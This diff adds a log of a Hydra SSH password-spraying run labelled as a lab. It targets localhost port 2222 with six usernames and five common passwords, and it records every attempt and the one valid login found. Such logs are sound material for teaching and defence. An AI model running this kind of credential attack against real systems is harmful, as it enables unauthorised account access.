@@ -1,0 +1,41 @@
+[lab] Alvo: 127.0.0.1:2222 | utilizadores: 6 | palavras-passe: 5
+Hydra v9.6 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-26 18:20:06
+[DATA] max 1 task per 1 server, overall 1 task, 30 login tries (l:6/p:5), ~30 tries per task
+[DATA] attacking ssh://127.0.0.1:2222/
+[ATTEMPT] target 127.0.0.1 - login "ana" - pass "Verao2026!" - 1 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "bruno" - pass "Verao2026!" - 2 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "carla" - pass "Verao2026!" - 3 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "diogo" - pass "Verao2026!" - 4 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "admin" - pass "Verao2026!" - 5 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "root" - pass "Verao2026!" - 6 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "ana" - pass "Mudar123" - 7 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "bruno" - pass "Mudar123" - 8 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "carla" - pass "Mudar123" - 9 of 30 [child 0] (0/0)
+[2222][ssh] host: 127.0.0.1   misc: (null)   login: carla   password: Mudar123
+[ATTEMPT] target 127.0.0.1 - login "diogo" - pass "Mudar123" - 10 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "admin" - pass "Mudar123" - 11 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "root" - pass "Mudar123" - 12 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "ana" - pass "Benfica1" - 13 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "bruno" - pass "Benfica1" - 14 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "diogo" - pass "Benfica1" - 16 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "admin" - pass "Benfica1" - 17 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "root" - pass "Benfica1" - 18 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "ana" - pass "Password1" - 19 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "bruno" - pass "Password1" - 20 of 30 [child 0] (0/0)
+[STATUS] 20.00 tries/min, 20 tries in 00:01h, 10 to do in 00:01h, 1 active
+[ATTEMPT] target 127.0.0.1 - login "diogo" - pass "Password1" - 22 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "admin" - pass "Password1" - 23 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "root" - pass "Password1" - 24 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "ana" - pass "Welcome1" - 25 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "bruno" - pass "Welcome1" - 26 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "diogo" - pass "Welcome1" - 28 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "admin" - pass "Welcome1" - 29 of 30 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "root" - pass "Welcome1" - 30 of 30 [child 0] (0/0)
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-26 18:21:35
+
+real	1m28.382s
+user	0m0.043s
+sys	0m0.063s
